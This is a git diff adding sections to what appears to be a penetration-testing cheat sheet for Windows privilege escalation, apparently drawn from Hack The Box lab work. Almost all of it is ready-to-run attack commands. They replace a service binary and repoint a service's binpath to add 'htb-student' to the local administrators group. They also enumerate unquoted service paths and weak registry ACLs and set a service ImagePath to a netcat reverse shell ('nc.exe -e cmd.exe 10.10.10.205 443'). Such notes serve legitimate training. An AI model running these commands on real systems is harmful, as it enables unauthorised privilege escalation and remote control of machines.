@@ -53,3 +53,40 @@ nc -lnvp 8443
  tasklist /svc | findstr "rundll32"
 C:\Windows\SysWOW64\SystemPropertiesAdvanced.exe
 ```
+
+# Weak Permissions
+[SharpUp](https://github.com/GhostPack/SharpUp/)
+
+```Powershell
+.\SharpUp.exe audit
+icacls "C:\Program Files (x86)\PCProtect\SecurityService.exe"
+
+# Replacing the Binary in CMD
+cmd /c copy /Y SecurityService.exe "C:\Program Files (x86)\PCProtect\SecurityService.exe"
+sc start SecurityService
+```
+
+[AccessChk](https://docs.microsoft.com/en-us/sysinternals/downloads/accesschk)
+
+```cmd
+accesschk.exe /accepteula -quvcw WindscribeService
+net localgroup administrators
+sc config WindscribeService binpath="cmd /c net localgroup administrators htb-student /add"
+sc stop WindscribeService
+sc start WindscribeService
+
+# Confirming the user has been added
+net localgroup administrators
+```
+
+### Unquoted Service Path
+```cmd
+sc qc SystemExplorerHelpService
+wmic service get name,displayname,pathname,startmode |findstr /i "auto" | findstr /i /v "c:\windows\\" | findstr /i /v """
+
+# Permissive Resistry ACLs
+accesschk.exe /accepteula "mrb3n" -kvuqsw hklm\System\CurrentControlSet\services
+
+# Powershell
+Set-ItemProperty -Path HKLM:\SYSTEM\CurrentControlSet\Services\ModelManagerService -Name "ImagePath" -Value "C:\Users\john\Downloads\nc.exe -e cmd.exe 10.10.10.205 443"
+Get-CimInstance Win32_StartupCommand | select Name, command, Location, User |fl
